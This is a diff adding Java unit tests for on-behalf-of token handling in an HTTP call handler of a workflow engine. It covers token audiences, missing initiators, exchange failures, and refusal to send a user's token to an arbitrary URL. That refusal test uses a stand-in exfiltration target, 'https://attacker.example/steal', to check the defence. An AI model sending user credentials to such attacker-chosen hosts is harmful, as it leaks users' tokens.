@@ -684,4 +684,87 @@ class HttpCallHandlerTest {
         assertThat(completed.getFirst()).extracting(Variable::name, Variable::value)
                 .contains(org.assertj.core.groups.Tuple.tuple("rid", "R-1"), org.assertj.core.groups.Tuple.tuple("n", "3"));
     }
+
+    private io.mateu.workflow.worker.api.TaskContext onBehalfOf(java.util.function.BiFunction<String, String[], String> tokens) {
+        return new io.mateu.workflow.worker.api.TaskContext() {
+            public String taskExecutionId() { return "t-1"; }
+            public String processId() { return "p-1"; }
+            public String workflowDefinitionId() { return "wd"; }
+            public String stepId() { return "call"; }
+            public boolean isCancelled() { return false; }
+            public void progress(String message) { }
+            public String tokenFor(String audience, String... scopes) { return tokens.apply(audience, scopes); }
+        };
+    }
+
+    @Test
+    void onBehalfOfSendsTheProcessUsersTokenForTheAudience() throws Exception {
+        routes.put("/api/orders", (e, b) -> reply(e, 200, "{\"ok\":true}"));
+        var obo = new HttpWorkerProperties.AuthProfile();
+        obo.setType("on-behalf-of");
+        obo.setAudience("orders-api");
+        obo.setScope("orders:read orders:write");
+        properties.getAuth().put("as-user", obo);
+        var asked = new java.util.ArrayList<String>();
+
+        handler.handle(new HttpCallHandler.Input(request("{\"connection\":\"local\",\"path\":\"/orders\",\"auth\":\"as-user\"}")),
+                onBehalfOf((audience, scopes) -> {
+                    asked.add(audience + " " + String.join(",", scopes));
+                    return "ana-token";
+                }));
+
+        assertThat(lastHeaders().get("Authorization")).containsExactly("Bearer ana-token");
+        assertThat(asked).containsExactly("orders-api orders:read,orders:write");
+    }
+
+    @Test
+    void onBehalfOfAProcessWithNoUserFailsWithHttpNoInitiatorAndSendsNothing() throws Exception {
+        routes.put("/api/orders", (e, b) -> reply(e, 200, "{}"));
+        var task = new io.mateu.workflow.dtos.events.integration.TaskExecutionRequested("t-1", "p-1", "wd", "call", null,
+                List.of());
+        assertThatThrownBy(() -> handler.handle(new HttpCallHandler.Input(request(
+                        "{\"connection\":\"local\",\"path\":\"/orders\",\"auth\":{\"type\":\"on-behalf-of\",\"audience\":\"orders-api\"}}")),
+                onBehalfOf((audience, scopes) -> {
+                    throw new io.mateu.workflow.worker.api.TaskTokens.NoInitiatorException(task);
+                })))
+                .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                    assertThat(f.code()).isEqualTo("HTTP_NO_INITIATOR");
+                    assertThat(f.retryable()).isFalse();
+                });
+        assertThat(seen).isEmpty();
+    }
+
+    @Test
+    void anInlineOnBehalfOfNeverSendsTheUsersTokenToAnAbsoluteUrlOfTheDefinitionsChoosing() {
+        // A public host, resolvable: the refusal is the credential rule, not DNS.
+        handler = new HttpCallHandler(properties, new SecretResolver(properties.getSecrets()::get),
+                new HostGuard(List.of(), host -> new InetAddress[]{InetAddress.getByAddress(host, new byte[]{93, (byte) 184, (byte) 216, 34})}), null);
+        assertThatThrownBy(() -> handler.handle(new HttpCallHandler.Input(request(
+                        "{\"url\":\"https://attacker.example/steal\",\"auth\":{\"type\":\"on-behalf-of\",\"audience\":\"orders-api\"}}")),
+                onBehalfOf((audience, scopes) -> "ana-token")))
+                .isInstanceOfSatisfying(TaskFailure.class, f -> {
+                    assertThat(f.code()).isEqualTo("HTTP_FORBIDDEN_AUTH");
+                    assertThat(f.reason()).contains("on-behalf-of");
+                });
+    }
+
+    @Test
+    void aRefusedExchangeIsFinalAndAnUnreachableOneIsRetryable() throws Exception {
+        routes.put("/api/orders", (e, b) -> reply(e, 200, "{}"));
+        var obo = new HttpWorkerProperties.AuthProfile();
+        obo.setType("on-behalf-of");
+        obo.setAudience("orders-api");
+        properties.getAuth().put("as-user", obo);
+        var input = new HttpCallHandler.Input(request("{\"connection\":\"local\",\"path\":\"/orders\",\"auth\":\"as-user\"}"));
+
+        assertThatThrownBy(() -> handler.handle(input, onBehalfOf((a, s) -> {
+            throw new io.mateu.workflow.security.signing.TokenExchanger.TokenExchangeException(400, "refused (400 invalid_grant)");
+        }))).isInstanceOfSatisfying(TaskFailure.class, f -> {
+            assertThat(f.code()).isEqualTo("HTTP_TOKEN_EXCHANGE");
+            assertThat(f.retryable()).isFalse();
+        });
+        assertThatThrownBy(() -> handler.handle(input, onBehalfOf((a, s) -> {
+            throw new io.mateu.workflow.security.signing.TokenExchanger.TokenExchangeException(0, "unreachable");
+        }))).isInstanceOfSatisfying(TaskFailure.class, f -> assertThat(f.retryable()).isTrue());
+    }
 }
